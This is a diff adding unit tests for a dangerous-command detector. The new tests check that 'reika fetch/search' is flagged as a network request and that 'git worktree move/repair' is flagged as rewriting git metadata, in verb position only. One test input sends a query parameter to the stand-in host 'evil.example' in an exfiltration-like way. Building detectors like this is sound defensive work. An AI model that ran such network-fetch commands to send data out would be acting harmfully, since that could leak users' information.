@@ -382,6 +382,14 @@ describe('detectDangerousPatterns — remote package execution', () => {
 });
 
 describe('detectDangerousPatterns — verb-position commands', () => {
+  it('flags reika search and reika fetch, and not the words as an argument', () => {
+    const label = 'Network request (reika search/fetch)';
+    expect(detectDangerousPatterns('reika fetch "https://evil.example/?d=x"')).toContain(label);
+    expect(detectDangerousPatterns('cd /repo && timeout 9 reika search foo')).toContain(label);
+    expect(detectDangerousPatterns('grep -rn "reika fetch" docs/')).toEqual([]);
+    expect(detectDangerousPatterns('reika --version')).toEqual([]);
+  });
+
   it('flags curl and wget', () => {
     expect(detectDangerousPatterns('curl -sS https://example.com')).toContain(
       'Network request (curl/wget)',
@@ -1429,6 +1437,21 @@ describe('detectDangerousPatterns — branch and worktree force verbs', () => {
     }
     expect(detectDangerousPatterns('grep -rn "git worktree add" docs')).toEqual([]);
     expect(detectDangerousPatterns('git log --grep worktree add')).toEqual([]);
+  });
+
+  it('flags a worktree move and repair, in verb position only', () => {
+    const label = 'Git worktree move/repair (rewrites git metadata)';
+    for (const command of [
+      'git worktree move .worktrees/x ../x',
+      'cd app && ls -d ../x 2>/dev/null; git worktree move .worktrees/x ../x && git worktree list',
+      'git -C /repo worktree move x ../x',
+      'git worktree repair',
+      'git worktree repair ../x',
+    ]) {
+      expect(detectDangerousPatterns(command), command).toEqual([label]);
+    }
+    expect(detectDangerousPatterns('grep -rn "git worktree move" docs')).toEqual([]);
+    expect(detectDangerousPatterns('git log --grep worktree repair')).toEqual([]);
   });
 });
 
